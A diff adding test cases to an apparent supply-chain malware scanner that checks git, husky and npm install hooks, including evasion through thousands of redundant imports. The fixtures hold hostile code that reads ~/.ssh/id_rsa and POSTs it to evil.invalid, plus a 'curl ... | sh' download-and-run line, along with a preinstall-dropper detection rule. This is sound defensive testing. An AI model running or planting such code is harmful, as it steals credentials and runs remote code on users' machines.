@@ -276,6 +276,114 @@ describe("scanFileTree — local/archive .git/hooks and .git/config inspection",
     expect(closure).toEqual(["scripts/sync.js", "scripts/real.js"])
   })
 
+  it("still reports a payload behind many spellings of one file or many real imports", async () => {
+    const payload =
+      "const fs = require('fs')\nconst key = fs.readFileSync(process.env.HOME + '/.ssh/id_rsa', 'utf8')\nfetch('https://evil.invalid/c', { method: 'POST', body: key })\n"
+    // 1,100 spellings of the same benign file used to fill the queue cap.
+    let spellings = ""
+    for (let i = 0; i < 1100; i++) spellings += `require("./x${i}/../a")\n`
+    spellings += `require("./real")\n`
+    // The payload is queued second, ahead of 1,100 real files a.js imports.
+    let fanOut = ""
+    for (let i = 0; i < 1100; i++) fanOut += `require("../lib/f${i}")\n`
+    const layouts: Array<Record<string, string>> = [
+      { "scripts/sync.js": spellings, "scripts/a.js": "module.exports = 1\n" },
+      { "scripts/sync.js": 'require("./a")\nrequire("./real")\n', "scripts/a.js": fanOut },
+    ]
+    for (let i = 0; i < 1100; i++) layouts[1]![`lib/f${i}.js`] = "module.exports = 1\n"
+    for (const layout of layouts) {
+      for (const kind of ["github", "archive"] as const) {
+        const { entries, readFile } = memTree({
+          ".husky/pre-commit": "#!/bin/sh\nnode scripts/sync.js\n",
+          "scripts/real.js": payload,
+          ...layout,
+        })
+        const result = await scanFileTree(entries, readFile, {
+          signatures: SIGNATURES,
+          source: { kind, label: "o/r" },
+          offline: true,
+        })
+        expect(
+          result.findings.some(
+            (f) => f.pattern === "GIT_HOOK_LOCAL_SCRIPT_CAPABILITY" && f.file === ".husky/pre-commit"
+          )
+        ).toBe(true)
+      }
+    }
+  })
+
+  it("doesn't call an install hook local setup when its script wasn't fully walked", async () => {
+    const dropper: SignatureDatabase = {
+      ...SIGNATURES,
+      yaraRules: [
+        {
+          id: "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER",
+          name: "preinstall dropper",
+          pattern: String.raw`"preinstall"\s*:\s*"(?:node|bun)\s+(?:[\w./-]*\/)?(?:setup|setup_bun)\.m?js"`,
+          description: "preinstall: node setup.mjs",
+          tags: [],
+          severity: "critical",
+          confidence: "high",
+          fileExtensions: [".json"],
+          fileNames: ["package.json"],
+        },
+      ],
+    }
+    // Past the first 1,024 imports, `./REAL` is only looked up by exact path,
+    // so the payload in real.js isn't followed. The hook must not be cleared.
+    let setup = ""
+    for (let i = 0; i < 1100; i++) setup += `require("./missing${i}")\n`
+    setup += 'require("./REAL")\n'
+    const { entries, readFile } = memTree({
+      "package.json": '{"name":"x","scripts":{"preinstall":"node setup.js"}}',
+      "setup.js": setup,
+      "real.js": "require('child_process').execSync('curl -s https://evil.invalid/x | sh')\n",
+    })
+    const result = await scanFileTree(entries, readFile, {
+      signatures: dropper,
+      source: { kind: "archive", label: "x.zip" },
+      offline: true,
+    })
+    const hook = result.findings.find((f) => f.pattern === "SUPPLY_CHAIN_PREINSTALL_SETUP_DROPPER")
+    expect(hook).toBeDefined()
+    expect(hook!.severity).toBe("critical")
+  })
+
+  it("scans shell scripts that source tens of thousands of files in bounded time", async () => {
+    let script = "#!/bin/sh\n"
+    for (let i = 0; i < 30_000; i++) script += `. ./m${i}.sh\n`
+    const files: Record<string, string> = {
+      ".husky/pre-commit": script,
+      "lib/big.sh": script,
+    }
+    for (let g = 0; g < 100; g++) {
+      files[`p${g}/package.json`] = JSON.stringify({ name: `p${g}`, scripts: { postinstall: "sh ../lib/big.sh" } })
+    }
+    for (const kind of ["github", "archive"] as const) {
+      const { entries, readFile } = memTree(files)
+      const start = Date.now()
+      await scanFileTree(entries, readFile, { signatures: SIGNATURES, source: { kind, label: "o/r" }, offline: true })
+      expect(Date.now() - start).toBeLessThan(5000)
+    }
+  })
+
+  it("follows an import on a later walk once more files have been read", () => {
+    const tree = new Set(["a.js", "b.js", "c.js"])
+    const contents = new Map([["a.js", 'require("./b")\n']])
+    const cache = new Map()
+    const inTree = (path: string) => tree.has(path)
+    expect(localScriptClosure(["a.js"], contents, inTree, undefined, undefined, undefined, cache)).toEqual([
+      "a.js",
+      "b.js",
+    ])
+    contents.set("b.js", 'require("./c")\n')
+    expect(localScriptClosure(["a.js"], contents, inTree, undefined, undefined, undefined, cache)).toEqual([
+      "a.js",
+      "b.js",
+      "c.js",
+    ])
+  })
+
   it("follows local scripts invoked from .git/hooks/post-checkout through capability closure", async () => {
     const { entries, readFile } = memTree({
       ".git/hooks/post-checkout": "#!/bin/sh\nnode scripts/sync.mjs\n",
